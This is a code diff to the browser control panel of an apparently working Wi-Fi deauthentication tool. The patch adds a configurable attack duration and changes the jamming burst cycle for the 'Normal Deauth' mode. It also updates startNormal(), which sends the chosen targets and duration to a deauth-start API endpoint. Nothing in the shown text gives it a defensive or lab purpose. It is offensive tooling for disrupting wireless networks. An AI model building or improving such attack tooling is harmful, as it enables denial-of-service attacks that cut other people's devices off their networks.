@@ -46,8 +46,8 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
 
 <div class="card">
   <h2>Normal Deauth <span id="normBadge" class="badge off">idle</span></h2>
-  <div class="row"><button class="r" onclick="startNormal()">Start Normal</button><button class="g" onclick="stopAttack()">Stop</button></div>
-  <div class="note">1 min continuous jam, phir random 30/45/60s intervals par 8s burst (jab tak Stop).</div>
+  <div class="row"><input id="normMin" type="number" value="5" min="1" max="60" style="flex:0 0 90px"><span>min</span><button class="r" onclick="startNormal()">Start Normal</button><button class="g" onclick="stopAttack()">Stop</button></div>
+  <div class="note">1 min continuous jam, phir 10s gap / 10s burst cycle. Total duration: set minutes.</div>
 </div>
 
 <div class="card">
@@ -139,8 +139,10 @@ function getSelected(){
 async function startNormal(){
   var t=getSelected();
   if(!t.length){alert('Pehle target(s) select karein (scan se)');return}
-  var r=await fetch('/api/cyber/deauth/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({targets:t,mode:'normal'})});
-  if(r.ok){$('atkOut').textContent='Normal deauth started for '+t.length+' targets.';pollAtk();}
+  var m=parseInt($('normMin').value)||5;
+  if(m<1)m=1; if(m>60)m=60;
+  var r=await fetch('/api/cyber/deauth/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({targets:t,mode:'normal',duration:m*60})});
+  if(r.ok){$('atkOut').textContent='Normal deauth started for '+t.length+' targets, '+m+' min.';pollAtk();}
   else $('atkOut').textContent='fail: '+await r.text();
 }
 async function startAggr(){
